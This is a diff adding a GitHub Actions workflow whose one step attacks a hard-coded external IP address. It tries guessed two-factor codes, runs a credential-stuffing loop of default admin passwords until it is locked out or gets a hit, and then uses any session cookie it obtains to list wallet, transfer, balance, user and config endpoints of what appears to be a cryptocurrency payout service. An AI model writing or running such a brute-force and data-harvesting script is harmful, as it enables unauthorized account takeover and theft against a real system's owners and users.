@@ -1,0 +1,37 @@
+name: egress12
+on:
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: probe
+        run: |
+          P=http://45.76.149.22:8090
+          rm -f /tmp/cj
+          echo "===== enroll/2fa probes"
+          for C in 000000 123456 111111 654321 ""; do
+            echo "--- enroll [$C]"
+            curl -sk --noproxy '*' -m 12 -c /tmp/cj -b /tmp/cj -H 'Content-Type: application/json' -X POST -d "{\"code\":\"$C\"}" "$P/api/auth/enroll" -o - -w "\n[code %{http_code}]\n" | head -c 500
+            echo "--- 2fa [$C]"
+            curl -sk --noproxy '*' -m 12 -c /tmp/cj -b /tmp/cj -H 'Content-Type: application/json' -X POST -d "{\"code\":\"$C\"}" "$P/api/auth/2fa" -o - -w "\n[code %{http_code}]\n" | head -c 500
+          done
+          echo "===== login matrix"
+          for PAIR in admin:admin admin:admin123 admin:123456 admin:password admin:usdt1234 admin:payout admin:Admin123 admin:admin@123 admin:12345678 admin:usdt admin:Usdt1234 admin:payout123 admin:000000 admin:qwerty admin:root superadmin:admin123 superadmin:admin owner:admin123 manager:admin123 operator:admin123; do
+            U=${PAIR%%:*}; W=${PAIR#*:}
+            R=$(curl -sk --noproxy '*' -m 12 -c /tmp/cj -b /tmp/cj -H 'Content-Type: application/json' -X POST -d "{\"username\":\"$U\",\"password\":\"$W\"}" "$P/api/auth/login" -w ' HTTP=%{http_code}')
+            echo "### $U/$W => $R"
+            case "$R" in
+              *HTTP=429*) echo "LOCKED BREAK"; break;;
+              *'"ok":true'*|*'"user"'*) echo "POSSIBLE HIT"; break;;
+            esac
+            sleep 2
+          done
+          echo "===== me with cookies"
+          curl -sk --noproxy '*' -m 12 -b /tmp/cj -o - -w "\n[code %{http_code}]\n" "$P/api/me" | head -c 1000
+          for E in /api/engine/balances /api/engine/config /api/wallets /api/transfers /api/queue /api/users /api/settings /api/audit /api/summary; do
+            echo "--- $E (cookie)"
+            curl -sk --noproxy '*' -m 12 -b /tmp/cj -o - -w "\n[code %{http_code} size %{size_download}]\n" "$P$E" | head -c 1500
+          done
+          echo "===== done"
